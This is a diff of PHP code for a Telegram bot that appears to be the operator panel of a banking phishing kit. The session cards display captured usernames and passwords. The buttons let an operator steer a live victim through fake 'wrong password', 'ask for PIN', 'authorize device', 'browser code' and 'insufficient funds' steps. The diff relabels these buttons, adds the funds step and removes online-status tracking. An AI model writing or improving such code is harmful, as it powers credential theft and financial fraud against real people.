@@ -68,31 +68,30 @@ function botonesSesion(string $sid): array
 {
     return [
         [
-            ['text' => 'Usuario no existe', 'callback_data' => "act|no_existe|{$sid}"],
-            ['text' => 'Contraseña incorrecta', 'callback_data' => "act|pass_err|{$sid}"],
+            ['text' => '🚫 Usuario no existe', 'callback_data' => "act|no_existe|{$sid}"],
+            ['text' => '🔑 Clave errónea', 'callback_data' => "act|pass_err|{$sid}"],
         ],
         [
-            ['text' => 'Pedir PIN', 'callback_data' => "act|pin|{$sid}"],
-            ['text' => 'PIN incorrecto', 'callback_data' => "act|pin_err|{$sid}"],
+            ['text' => '🔢 Pedir PIN', 'callback_data' => "act|pin|{$sid}"],
+            ['text' => '❌ PIN incorrecto', 'callback_data' => "act|pin_err|{$sid}"],
         ],
         [
-            ['text' => 'Autorizar dispositivo', 'callback_data' => "act|dev_ok|{$sid}"],
-            ['text' => 'Dispositivo no autorizado', 'callback_data' => "act|dev_err|{$sid}"],
+            ['text' => '✅ Autorizar disp.', 'callback_data' => "act|dev_ok|{$sid}"],
+            ['text' => '⛔ Sin autorizar', 'callback_data' => "act|dev_err|{$sid}"],
         ],
         [
-            ['text' => 'Código navegador', 'callback_data' => "act|nav_code|{$sid}"],
-            ['text' => '@', 'callback_data' => "act|arroba|{$sid}"],
+            ['text' => '🌐 Cód. navegador', 'callback_data' => "act|nav_code|{$sid}"],
+            ['text' => '📧 @', 'callback_data' => "act|arroba|{$sid}"],
         ],
         [
-            ['text' => 'Desbloquear', 'callback_data' => "act|desbloquear|{$sid}"],
+            ['text' => '💰 Fondos insuficientes', 'callback_data' => "act|fondos_insuf|{$sid}"],
+            ['text' => '🔓 Desbloquear', 'callback_data' => "act|desbloquear|{$sid}"],
         ],
     ];
 }
 
 function formatearTarjetaSesion(string $sid, array $s): string
 {
-    $enLinea = estaEnLinea($s);
-    $conexionTexto = $enLinea ? '🟢 Activo' : '⚪ Desconectado';
     $estado = (string)($s['estado'] ?? 'activo');
     $intentosPass = (int)($s['intentos_pass_err'] ?? 0);
     $usuario = (string)($s['campo1'] ?? '-');
@@ -105,8 +104,7 @@ function formatearTarjetaSesion(string $sid, array $s): string
 
     $lineas = [
         "📌 <b>Sesión</b> | <code>{$sid}</code>",
-        "📡 <b>Estado:</b> {$conexionTexto}",
-        "📋 <b>Paso:</b> {$estado}",
+        "📋 <b>Estado / Paso:</b> {$estado}",
         "👤 <b>Usuario:</b> <code>{$usuario}</code>",
         "🔑 <b>Clave:</b> <code>{$clave}</code>",
         "⚠️ <b>Intentos clave errónea:</b> {$intentosPass}/3",
@@ -186,13 +184,5 @@ function reenviarTarjetaTelegram(string $sid, array &$s): void
 
 function sincronizarEstadoConexionTelegram(string $sid, array &$s): bool
 {
-    $enLineaActual = estaEnLinea($s);
-    $estadoPrevio = $s['ultima_conexion_telegram'] ?? null;
-
-    if ($estadoPrevio === null || $estadoPrevio !== $enLineaActual) {
-        $s['ultima_conexion_telegram'] = $enLineaActual;
-        reenviarTarjetaTelegram($sid, $s);
-        return true;
-    }
     return false;
 }
